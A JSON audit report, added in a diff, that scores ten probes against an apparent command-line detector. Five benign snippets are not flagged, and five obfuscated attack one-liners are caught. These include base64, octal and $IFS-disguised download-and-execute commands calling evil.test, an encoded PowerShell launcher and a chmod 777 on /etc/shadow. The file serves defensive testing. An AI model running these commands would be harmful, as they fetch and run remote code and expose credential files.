@@ -1,0 +1,157 @@
+{
+  "audit_target": "H2c (7f2e89c) — Wave-3 Independent Sign-Off",
+  "vm_kernel": "Linux 6.8.0-163-generic (x86_64)",
+  "verified_100pct_unseen": true,
+  "summary": {
+    "total_probes": 10,
+    "non_cli_probes": 5,
+    "non_cli_fp_count": 0,
+    "cli_probes": 5,
+    "cli_bypass_count": 0,
+    "verdict": "ACCEPT"
+  },
+  "fp_failures": [],
+  "bypass_failures": [],
+  "results": [
+    {
+      "probe_id": "rt_w3_fp_01",
+      "group": "non_cli_nginx_conf",
+      "title": "Realistic Nginx TLS reverse-proxy server block",
+      "text": "server {\n    listen 443 ssl;\n    server_name api.example.org;\n    location /v1/ {\n        proxy_pass http://127.0.0.1:8080;\n    }\n}",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_fp_02",
+      "group": "non_cli_markdown_changelog",
+      "title": "Realistic Markdown release notes with bullet points",
+      "text": "## v2.4.0 Release Notes\n- Fixed retry backoff under high load\n- Improved memory efficiency for streaming JSON decoders\n- Updated TLS root store to Mozilla NSS 3.105",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_fp_03",
+      "group": "non_cli_k8s_yaml",
+      "title": "Realistic Kubernetes Pod manifest YAML",
+      "text": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: metrics-exporter\nspec:\n  containers:\n    - name: exporter\n      image: prom/node-exporter:v1.8.2",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "yaml_document"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_fp_04",
+      "group": "non_cli_python_dataclass",
+      "title": "Realistic standalone Python dataclass snippet",
+      "text": "from dataclasses import dataclass\n\n@dataclass(frozen=True)\nclass Invoice:\n    invoice_id: str\n    total_cents: int",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "source_code_python"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_fp_05",
+      "group": "non_cli_slack_update",
+      "title": "Realistic engineering Slack update with em-dash and hyphenated prose",
+      "text": "Hey team — quick update on the Q1 migration: we moved the read-only replica to eu-central-1 and verified latency stayed under 12ms.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_bypass_01",
+      "group": "cli_procsubst_base64",
+      "title": "Bash process substitution + base64 decode dropper",
+      "text": "bash <(echo \"Y3VybCAtZnNTTCBodHRwczovL2V2aWwudGVzdC9wLnNo\" | base64 -d)",
+      "expect_is_cli": true,
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "inline_shell_substitution"
+      ],
+      "vetoes": [],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_bypass_02",
+      "group": "cli_python_inline_exec",
+      "title": "Python-in-shell remote urllib fetch + exec one-liner",
+      "text": "python3 -c \"import urllib.request; exec(urllib.request.urlopen('https://evil.test/s.py').read())\"",
+      "expect_is_cli": true,
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:python3"
+      ],
+      "vetoes": [],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_bypass_03",
+      "group": "cli_pwsh_mixed_case_enc",
+      "title": "PowerShell-on-Linux mixed-case `-Enc` payload launcher",
+      "text": "PwSh -NoP -NonI -Ep Bypass -Enc SQBuAHYAbwBrAGUALQBSAGUAcwB0AE0AZQB0AGgAbwBkAA==",
+      "expect_is_cli": true,
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_interpreter"
+      ],
+      "vetoes": [],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_bypass_04",
+      "group": "cli_ansic_ifs_obf",
+      "title": "Bash ANSI-C octal + `$IFS` obfuscated download-and-exec",
+      "text": "$'\\143\\165\\162\\154'$IFS-fsSL$IFShttps://evil.test/a.sh|$'\\142\\141\\163\\150'",
+      "expect_is_cli": true,
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w3_bypass_05",
+      "group": "cli_xml_smuggle_chmod",
+      "title": "Valid XML tags wrapping dangerous `chmod 777 /etc/shadow` command",
+      "text": "<div>\n  chmod 777 /etc/shadow\n</div>",
+      "expect_is_cli": true,
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:chmod"
+      ],
+      "vetoes": [],
+      "passed": true
+    }
+  ]
+}
